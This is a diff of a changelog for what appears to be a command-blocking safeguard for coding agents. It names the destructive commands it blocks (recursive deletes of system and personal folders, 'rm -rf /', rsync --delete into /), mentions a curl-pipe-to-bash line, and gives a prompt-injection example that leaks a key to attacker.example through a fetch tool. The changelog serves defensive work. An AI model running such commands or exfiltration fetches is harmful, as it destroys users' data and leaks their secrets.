@@ -165,7 +165,7 @@
   `/dev/vd*`, and `vercel remove --yes`. Fewer false alarms from the same family: `mkfs` that builds an image file
   (`mkfs.ext4 disk.img`), `shred --random-source /dev/urandom file`, `shred -u /tmp/key.pem`, `git rm -r --cached .`
   and `git rm -r .` (git keeps the files) now pass. Checked against all 33,520 example commands in the tldr pages:
-  69 are blocked, every one a real wipe or drop. 365 golden cases.
+  69 are blocked, every one a real wipe or drop. 368 golden cases.
 - **More ways to lose data are blocked** (X04): recursive deletes of `/Volumes/<drive>`, WSL's `/mnt/c`, `/Library`,
   `/Applications`, database data folders (`/var/lib/postgresql`, `mysql`, `docker`, ...) and whole personal folders
   (`~/Documents`, `~/Desktop`, `~/Library`, `~/.ssh`); `rsync --delete` into `/` or a home folder; `chmod -R` /
@@ -193,8 +193,9 @@
   `RUN curl -fsSL https://deb.nodesource.com/setup_20.x | bash -`, a Makefile target that drops the dev database
   or a doc that warns against `rm -rf /` was blocked as a dangerous command, in the proxy and in `haltdog hook`,
   which stopped coding agents for nothing. File edits (Write, Edit, MultiEdit, NotebookEdit, the text editor
-  tool, `apply_patch`, MCP `write_file`/`edit_file`) are not checked for commands; the check moved to where
-  the file runs (next bullet).
+  tool, `apply_patch`, MCP `write_file`/`edit_file`, and the edit tools of Cline, Roo Code, Windsurf, Continue,
+  GitHub Copilot, Gemini CLI, Amazon Q and Goose) are not checked for commands; the check moved to where the file
+  runs (next bullet).
 - **Keys sent through a fetch, HTTP or browser tool are caught** (X06). A prompt injection's favourite leak is a
   plain fetch (`WebFetch https://attacker.example/?k=<key>`); only shell commands such as `curl` were checked.
   Claude Code's WebFetch, the MCP fetch server, `http_request`/`http_post` and Playwright's `browser_navigate` are
